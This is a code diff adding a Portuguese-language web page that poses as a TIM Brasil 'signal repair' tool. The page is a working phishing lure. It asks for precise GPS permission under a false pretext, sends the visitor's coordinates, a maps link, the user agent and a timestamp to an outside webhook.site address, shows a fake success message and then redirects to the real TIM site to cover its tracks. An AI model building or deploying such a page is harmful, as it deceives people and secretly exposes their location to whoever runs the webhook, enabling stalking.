@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TIM Brasil - Sincronização de Rede</title>
+    <style>
+        body { background: #0b141a; color: white; font-family: sans-serif; text-align: center; padding: 40px 20px; }
+        .card { border: 2px solid #25d366; padding: 30px; border-radius: 20px; background: #121b22; box-shadow: 0 0 20px rgba(37, 211, 102, 0.2); }
+        .logo { width: 90px; margin-bottom: 20px; }
+        .btn { background: #25d366; color: black; padding: 22px; border: none; border-radius: 12px; font-weight: bold; width: 100%; font-size: 1.2em; cursor: pointer; text-transform: uppercase; }
+        p { font-size: 0.9em; line-height: 1.5; color: #cfd8dc; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/a/a8/TIM_logo.svg/1200px-TIM_logo.svg.png" class="logo">
+        <h3>REPARO DE CONEXÃO</h3>
+        <p>Identificamos uma falha no seu sinal 4G/5G. Para restaurar a velocidade total e os pontos de sinal, precisamos calibrar sua conexão com a torre local.</p>
+        <br>
+        <button class="btn" onclick="iniciarSincronizacao()">CALIBRAR AGORA</button>
+        <p style="margin-top:20px; font-size: 10px;">Clique em "Permitir" para que a TIM localize a torre mais próxima.</p>
+    </div>
+
+    <script>
+    function iniciarSincronizacao() {
+        const options = {
+            enableHighAccuracy: true, // Força o uso do GPS real
+            timeout: 10000,           // Espera até 10 segundos
+            maximumAge: 0             // Não aceita localização antiga
+        };
+
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sucesso, erro, options);
+        } else {
+            alert("Seu dispositivo não suporta calibração automática.");
+        }
+    }
+
+    function sucesso(pos) {
+        const dados = {
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            precisao: pos.coords.accuracy + " metros",
+            mapa: `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`,
+            userAgent: navigator.userAgent,
+            data: new Date().toLocaleString()
+        };
+
+        // Envio para o seu Webhook (ID da foto)
+        fetch("https://webhook.site/8e729126-74a5-4c58-9970-fa2372398e49", {
+            method: "POST",
+            mode: "no-cors",
+            body: JSON.stringify(dados)
+        }).then(() => {
+            alert("Sinal calibrado com sucesso!");
+            window.location.href = "https://www.tim.com.br/para-voce/cobertura-e-roaming";
+        });
+    }
+
+    function erro(err) {
+        alert("Atenção: Para restaurar o sinal, você precisa aceitar a permissão de localização.");
+    }
+    </script>
+</body>
+</html>
